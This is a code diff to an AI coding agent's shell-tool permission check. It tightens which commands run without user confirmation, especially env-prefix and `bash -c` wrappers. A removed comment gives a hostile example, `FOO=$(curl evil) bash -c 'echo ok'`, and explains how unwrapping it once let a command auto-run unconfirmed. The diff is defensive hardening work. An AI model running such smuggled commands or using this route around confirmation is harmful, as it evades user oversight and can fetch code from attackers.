@@ -95,6 +95,7 @@ import {
   getShellConfiguration,
   getShellDisplayName,
   hasShellSubstitution,
+  normalizeMonitorCommand,
   SHELL_SELF_KILL_REJECTION,
   type ShellConfiguration,
   type ShellType,
@@ -109,7 +110,10 @@ import {
   extractCommandRules,
   parseShellCommand,
 } from '../utils/shellAstParser.js';
-import { isUnpromptedShellRead } from '../permissions/shell-read-scope.js';
+import {
+  canInspectShellDirectory,
+  isUnpromptedShellRead,
+} from '../permissions/shell-read-scope.js';
 import { canReadWithoutApproval } from './file-read-permission.js';
 import type Parser from 'web-tree-sitter';
 import {
@@ -3302,19 +3306,18 @@ export class ShellToolInvocation extends BaseToolInvocation<
   }
 
   private isDirectoryOutsideWorkspace(): boolean {
+    const { directory } = this.params;
     return (
-      !!this.params.directory &&
-      !this.config
-        .getWorkspaceContext()
-        .isPathWithinWorkspace(this.params.directory)
+      !!directory &&
+      (!canInspectShellDirectory(directory) ||
+        !this.config.getWorkspaceContext().isPathWithinWorkspace(directory))
     );
   }
 
   /**
    * AST-based permission check for the shell command.
    * - An explicit `directory` outside the workspace → 'ask'
-   * - Substitution-bearing commands (any form, including inside an
-   *   env-prefix wrapper that `stripShellWrapper` would discard) → 'ask'
+   * - Substitution-bearing commands and shell wrappers → 'ask'
    * - Read-only commands on paths `read_file` may read unasked → 'allow'
    * - All other commands → 'ask'
    */
@@ -3323,20 +3326,10 @@ export class ShellToolInvocation extends BaseToolInvocation<
     // Like read_file outside the workspace: ask rather than reject at build
     // time, so an approval (or YOLO) can let it run.
     if (this.isDirectoryOutsideWorkspace()) return 'ask';
-    // Gate on the RAW command before `stripShellWrapper` runs.
-    // `stripShellWrapper` drops leading env-assignment tokens AND
-    // unwraps `bash -c '...'` to its inner script — so for
-    // `FOO=$(curl evil) bash -c 'echo ok'` the stripped form is just
-    // `echo ok`, which the AST classifies as read-only. Without this
-    // gate the command auto-executes silently with no confirmation
-    // dialog and no warning. See PR #4386 R6 (cid 3298521039).
-    if (hasShellSubstitution(this.params.command)) {
-      return 'ask';
-    }
+    const { command } = this.params;
+    if (hasShellSubstitution(command)) return 'ask';
 
-    const command = stripShellWrapper(this.params.command);
-
-    // AST-based read-only detection
+    // A wrapper can change the shell or environment used by its script.
     try {
       const isReadOnly = await isUnpromptedShellRead(
         command,
@@ -3363,6 +3356,10 @@ export class ShellToolInvocation extends BaseToolInvocation<
     _abortSignal: AbortSignal,
   ): Promise<ToolCallConfirmationDetails> {
     const command = stripShellWrapper(this.params.command);
+    const { safetyCommand, spawnCommand } = normalizeMonitorCommand(
+      this.params.command,
+    );
+    const wrapped = safetyCommand !== spawnCommand;
     const pm = this.config.getPermissionManager?.();
     const cwd = this.params.directory || this.config.getTargetDir();
     const sedInfo = this.getSedEditInfo();
@@ -3414,7 +3411,7 @@ export class ShellToolInvocation extends BaseToolInvocation<
     const subCommands = splitCommands(command);
     const confirmableSubCommands: string[] = [];
     for (const sub of subCommands) {
-      if (this.config.getShellExecutionSandbox?.()) {
+      if (wrapped || this.config.getShellExecutionSandbox?.()) {
         confirmableSubCommands.push(sub);
         continue;
       }
@@ -3462,15 +3459,17 @@ export class ShellToolInvocation extends BaseToolInvocation<
     // Extract minimum-scope permission rules only for sub-commands that
     // actually need confirmation.
     let permissionRules: string[] = [];
-    try {
-      const allRules: string[] = [];
-      for (const sub of effectiveSubCommands) {
-        const rules = await extractCommandRules(sub);
-        allRules.push(...rules);
+    if (!wrapped) {
+      try {
+        const allRules: string[] = [];
+        for (const sub of effectiveSubCommands) {
+          const rules = await extractCommandRules(sub);
+          allRules.push(...rules);
+        }
+        permissionRules = [...new Set(allRules)].map((rule) => `Bash(${rule})`);
+      } catch (e) {
+        debugLogger.warn('Failed to extract command rules:', e);
       }
-      permissionRules = [...new Set(allRules)].map((rule) => `Bash(${rule})`);
-    } catch (e) {
-      debugLogger.warn('Failed to extract command rules:', e);
     }
 
     // Flag command substitution ($(), backticks, <(), >()) so the user
@@ -3494,6 +3493,7 @@ export class ShellToolInvocation extends BaseToolInvocation<
       command: this.params.command,
       rootCommand: rootCommands.join(', '),
       permissionRules,
+      ...(wrapped ? { hideAlwaysAllow: true } : {}),
       onConfirm: async (
         _outcome: ToolConfirmationOutcome,
         _payload?: ToolConfirmationPayload,
